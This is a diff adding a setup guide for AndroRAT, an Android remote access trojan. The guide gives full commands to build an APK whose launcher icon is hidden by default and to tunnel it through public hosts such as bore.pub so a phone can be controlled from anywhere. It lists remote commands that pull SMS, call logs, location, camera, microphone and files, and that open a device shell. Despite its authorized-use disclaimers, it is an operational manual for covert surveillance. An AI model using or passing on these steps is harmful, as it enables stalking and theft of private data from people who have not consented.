@@ -1,0 +1,351 @@
+# AndroRAT — Complete Setup Guide for New Users
+
+This guide takes you from a clean machine to a working AndroRAT session (local
+WiFi or over the internet) with the web console, including verification steps
+and troubleshooting. It assumes no prior setup.
+
+> **Use this only on devices you own or are explicitly authorized to test.**
+> The command channel is plaintext and unauthenticated (see the security
+> notice in the README). Everything below is for controlled, authorized
+> testing and learning.
+
+---
+
+## 0. What you are setting up
+
+```
+   ┌──────────────────┐         LAN / WiFi  ──or──  tunnel (bore / pinggy)
+   │  Android device  │  ─────────────────────────────────────────────┐
+   │  (the APK)       │   phone dials OUT to the endpoint             │
+   └──────────────────┘                                               ▼
+   ┌──────────────────────────────────────────────────────────────────────┐
+   │  Your computer:  listener (androRAT.py --shell)  +  web console      │
+   └──────────────────────────────────────────────────────────────────────┘
+```
+
+Two pieces:
+
+* **The APK** (Android client) — installed once on the test device.
+* **The server** (`androRAT.py`) — runs on your computer; gives you the CLI
+  interpreter and the web console.
+
+There is nothing to install on the phone besides the APK. For internet mode
+there is one extra tool (a tunnel, `bore`), described in section 5.
+
+---
+
+## 1. Prerequisites
+
+### 1.1 Software (your computer)
+
+| Tool | Version | Needed for | Check with |
+|---|---|---|---|
+| Python | 3.6+ (3.11 tested) | everything | `python3 --version` |
+| Java | 8 (11–17 usually fine) | building the APK (apktool path) | `java -version` |
+| git | any recent | cloning the repo | `git --version` |
+| bore (optional) | v0.6+ | internet mode with a stable endpoint | `bore --version` |
+| Android Studio (optional) | recent | alternative APK build, no Java-8 apktool path | — |
+| adb (optional) | any | installing the APK over USB | `adb devices` |
+
+No pip packages are required — the server is pure standard library. (The test
+suite needs `pytest` only: `pip3 install pytest`.)
+
+**Per-OS install notes**
+
+* **Ubuntu / Debian / WSL**
+  ```bash
+  sudo apt update
+  sudo apt install -y python3 default-jre git
+  ```
+* **macOS** (with [Homebrew](https://brew.sh))
+  ```bash
+  brew install python git
+  brew install --cask temurin@8      # Java 8
+  ```
+* **Windows**
+  * Python: https://www.python.org/downloads/ — tick **“Add python.exe to PATH”**.
+  * Java 8: https://adoptium.net/releases (Temurin 8 JDK, Windows x64 `.msi`).
+  * git: https://git-scm.com/download/win
+  * Run all commands in **PowerShell** or **Command Prompt**. If `python3` is
+    not recognized, use `python` instead.
+
+### 1.2 The test device
+
+* Android **4.1 to 15** (see the support matrix in the README for modern limits:
+  background clipboard, hidden IMEI on Android 10+, audio needs Android 8+, …).
+* Developer options → **USB debugging** on (for `adb install`), or just a file
+  manager to open the APK (enable “install unknown apps”).
+* For a clean install later: Settings → Apps → the app → clear data / uninstall.
+
+---
+
+## 2. Get the code
+
+```bash
+git clone https://github.com/singhbhatiaryan/AndroRAT.git
+cd AndroRAT
+```
+
+What matters in the tree:
+
+| Path | What it is |
+|---|---|
+| `androRAT.py` | CLI entry point (`--build`, `--shell`, `--tunnel`) |
+| `utils.py` | protocol server, session loop, APK build |
+| `tunnel.py` | bore / pinggy tunnel management |
+| `dashboard.py`, `logger.py`, `web/` | web console + event log |
+| `Android_Code/` | Android app source (Android Studio project) |
+| `Compiled_apk/` | legacy smali snapshot used by the apktool build |
+| `Jar_utils/` | prebuilt `apktool.jar` + `sign.jar` (checksums in README) |
+| `tests/` | `python3 -m pytest tests/` |
+| `Dumps/` | everything received from the device lands here |
+| `logs/` | web console / session event logs (`session-*.log`) |
+
+---
+
+## 3. Sanity check (30 seconds)
+
+```bash
+python3 -m pytest tests/
+```
+
+Expected: `37 passed`. If Python complains about missing `pytest`:
+
+```bash
+pip3 install pytest
+# on newer Debian/Ubuntu:  pip3 install --break-system-packages pytest
+```
+
+---
+
+## 4. Build and install the APK
+
+You need the APK **once per endpoint**: the IP/port (or tunnel endpoint) is
+baked in at build time. Rebuild whenever the endpoint changes (or pin the
+tunnel port — section 5 — so it never changes).
+
+### 4.1 Path A — one command (apktool; needs Java 8)
+
+**Local WiFi (your LAN IP):**
+
+```bash
+# find your LAN IP:  ip addr | grep inet   (Linux)  /  ipconfig  (Windows)
+python3 androRAT.py --build -i 192.168.1.5 -p 8000 -o test.apk
+```
+
+**Internet (tunnel endpoint):**
+
+```bash
+python3 androRAT.py --build --tunnel bore --tunnel-port 41235 -o test.apk
+```
+
+Flags:
+
+| Flag | Meaning |
+|---|---|
+| `-i` / `-p` | IP/hostname and port the phone connects to (required without `--tunnel`) |
+| `-o` | output APK name (default `karma.apk`) |
+| `--tunnel bore\|pinggy` | build against a public tunnel endpoint instead of `-i` |
+| `--tunnel-port` | pin the public port (bore) so the APK survives tunnel restarts |
+| `-icon` | show a visible launcher icon (default: hidden icon) |
+
+Success looks like:
+
+```
+[INFO] Tunnel [bore] endpoint: bore.pub:41235  ->  127.0.0.1:8000
+[....] Building the apk.....
+[SUCCESS] Successfully signed the apk test.apk
+```
+
+### 4.2 Path B — Android Studio
+
+1. Open the `Android_Code/` folder in Android Studio, let Gradle sync.
+2. **Build → Build Bundle(s)/APK(s) → Build APK(s)**.
+3. APK lands at `Android_Code/app/build/outputs/apk/debug/app-debug.apk`.
+
+(The Studio project connects to whatever `config` shows in the app — the
+apktool path is the one that auto-bakes your endpoint; for Studio builds set
+the IP/port in the app source as described in the README.)
+
+### 4.3 Install on the device
+
+**Over USB (easiest):**
+
+```bash
+adb devices                # phone must show up (accept the RSA prompt)
+adb install -r test.apk
+```
+
+**By hand:** copy `test.apk` to the phone (USB, cloud, whatever), open it,
+allow “install unknown apps” for your file manager, install, **open the app
+once** and grant the permission prompts (storage, microphone, camera as
+needed).
+
+---
+
+## 5. Run a session
+
+### 5.1 Local WiFi (same network)
+
+```bash
+python3 androRAT.py --shell -i 0.0.0.0 -p 8000
+```
+
+Within seconds the device connects and the interpreter starts:
+
+```
+[INFO] Listening on 0.0.0.0:8000 (plaintext, unauthenticated)
+[INFO] Web console at http://127.0.0.1:8787
+Got connection from ('192.168.1.23', 51344)  (protocol: v2, model: Pixel 7)
+Interpreter:/>
+```
+
+Type `deviceInfo`, `help`, or anything from section 7. The listener survives
+`exit` — the device reconnects on its own.
+
+### 5.2 Internet / mobile data (any network on the phone)
+
+The phone dials **out** to a public tunnel endpoint, so no ports need opening
+anywhere. Recommended setup — **bore with a pinned port**:
+
+```bash
+# one-time: install bore (https://github.com/ekzhang/bore releases, or
+#            cargo install bore-cli)
+python3 androRAT.py --build --tunnel bore --tunnel-port 41235 -o test.apk
+# this also starts the tunnel + listener + web console in one step
+```
+
+Install `test.apk` on the phone — mobile data, a friend’s WiFi, anywhere. The
+phone connects to `bore.pub:41235`; traffic flows through the tunnel to your
+machine. Because the port is pinned, the same APK keeps working after you
+reboot your machine (as long as that bore.pub port is still free).
+
+Alternatives:
+
+* `--tunnel pinggy` — zero install (stock ssh), but the free tier drops after
+  **60 minutes** and gives you a new port each run (rebuild the APK then).
+* Direct `-i <public IP> -p <port>` if your ISP gives you a real public IP
+  with port forwarding on the router.
+
+Read the “Understand the exposure” paragraph in the README before internet
+mode: the channel is plaintext and unauthenticated.
+
+### 5.3 Web console
+
+Every server run serves the console at `http://127.0.0.1:8787`:
+
+| Tab | What it does |
+|---|---|
+| Overview | session state, device info, counters, one-click command cards |
+| Terminal | live interpreter feed + command bar (shares commands with the CLI) |
+| Logs | every event, filter/search/export/clear |
+| Errors | grouped issues with counts and first/last seen |
+| Dumps | gallery of images, screenshots, audio, video, text |
+
+Useful flags:
+
+```bash
+python3 androRAT.py --shell -i 0.0.0.0 -p 8000 \
+    --web-port 8787 --web-host 127.0.0.1 --web-token mysecret
+```
+
+If you expose the console beyond your machine (`--web-host 0.0.0.0`), **always**
+set `--web-token` and open it as `http://<host>:8787/?token=mysecret`.
+
+---
+
+## 6. First-run checklist (did it work?)
+
+1. `python3 -m pytest tests/` → `37 passed`.
+2. Build prints `Successfully signed the apk ...`.
+3. After opening the app on the phone: the console shows `Got connection from ...`.
+4. `deviceInfo` answers with manufacturer/model.
+5. `getSMS inbox` writes `Dumps/inbox_<timestamp>.txt`.
+6. `screenshot` shows the **system capture-consent prompt on the phone**; on
+   accept, `Dumps/Screenshot_<timestamp>.png` appears (and shows in the
+   console’s Dumps tab).
+7. The web console opens, the status pill turns green, and quick-command
+   buttons produce replies.
+
+---
+
+## 7. Command reference
+
+Typed at `Interpreter:/>` (or the web console command bar):
+
+| Command | What it does | Notes |
+|---|---|---|
+| `deviceInfo` | manufacturer, model, Android release | |
+| `getSMS inbox` / `getSMS sent` | SMS boxes → `Dumps/*.txt` | needs SMS permission |
+| `getCallLogs` | call history → `Dumps/*.txt` | |
+| `getLocation` | GPS/network coordinates | |
+| `getIP` / `getMACAddress` | network identifiers | |
+| `getSimDetails` | SIM / subscription details | IMEI hidden on Android 10+ |
+| `getClipData` | current clipboard text | empty on Android 10+ in background |
+| `camList` | list camera IDs | |
+| `takepic <id>` | photo from camera `id` (`0` back, `1` front typical) | needs camera permission |
+| `screenshot` | screen capture → `Dumps/*.png` | **always prompts on-device** |
+| `startVideo <id>` / `stopVideo` | video recording → `Dumps/*.mp4` | needs overlay grant on Android 7+ |
+| `startAudio` / `stopAudio` | audio recording → `Dumps/*.m4a` | needs Android 8+ |
+| `shell` | interactive device shell | inside it: `getfile <device-path>` pulls a file to `Dumps/`, `putfile <local-path>` uploads to `/sdcard/temp/`, `exit` returns |
+| `vibrate <n>` | buzz `n` times | |
+| `clear` | clear the console screen | |
+| `help` | command list | |
+| `exit` | close the session | device reconnects by itself |
+
+---
+
+## 8. Where things land
+
+| Item | Location |
+|---|---|
+| SMS/call dumps, photos, audio, video, screenshots, files | `Dumps/` |
+| Session event log (also shown in the console) | `logs/session-<timestamp>.log` |
+| Built APK | repo root (the `-o` name) |
+| Commands | CLI and web console share one queue — either can drive the device |
+
+---
+
+## 9. Troubleshooting
+
+| Symptom | Cause | Fix |
+|---|---|---|
+| `Java not installed or found` | no `java` on PATH | install Java 8 (section 1.1), reopen the terminal |
+| `Port must be between 1 and 65535` | missing/bad `-p` | pass `-p 8000` etc. |
+| `Address already in use` | port busy | other `-p`, or stop the old run (`Ctrl+C`) |
+| `Building Failed` / `Signing Failed` | Java too old/new or truncated jars | use Java 8; verify jar checksums (README) |
+| APK installs but no connection | wrong IP baked in; AP isolation; firewall | rebuild with the current IP; use `0.0.0.0` for `--shell`; allow Python through the firewall; some routers isolate WiFi clients |
+| `Handshake failed: ... protocol error` | very old prebuilt APK speaking an unknown protocol | rebuild the APK from this version |
+| Connection drops on `exit` | normal | the device reconnects; keep `--shell` running |
+| `screenshot` saves nothing | consent prompt declined, or Android < 5 | accept the prompt on the device |
+| `startAudio` refuses | Android < 8 | expected; the app says so |
+| No audio/video file after `stopAudio`/`stopVideo` | OEM task killers / screen off | keep the screen on; whitelist the app in the OEM battery manager (Xiaomi/Huawei/Oppo/…) |
+| Web console won’t load | bound to `127.0.0.1`, accessed remotely | `--web-host 0.0.0.0 --web-token <secret>` and use `?token=` |
+| Tunnel: `port already in use` (bore) | pinned public port taken | pick another `--tunnel-port` and rebuild |
+| Tunnel: device worked, then died | pinggy’s 60-minute limit | expected on pinggy; switch to bore |
+| `putfile`/`getfile` fail on huge files | device-side size guard | expected; the message says so |
+
+---
+
+## 10. Keeping the project fresh
+
+```bash
+git pull
+python3 -m pytest tests/         # re-verify
+```
+
+If you develop the Android sources in `Android_Code/`, the `Compiled_apk`
+smali tree (apktool build) is a manually-maintained snapshot — see the TODO
+section of the README for regenerating it wholesale.
+
+---
+
+## 11. Responsible use
+
+* Test only devices you own or are explicitly authorized to test.
+* Prefer local WiFi; if you use tunnels, pin the port, use `--web-token`, and
+  remember the channel is **plaintext** — do not push sensitive data through
+  it on untrusted networks.
+* Known roadmap items (see README TODO): authenticated/encrypted transport,
+  HTTP/WS transport (which also unlocks zrok/Cloudflare tunnels),
+  targetSdk 33+ modernization, multi-client.
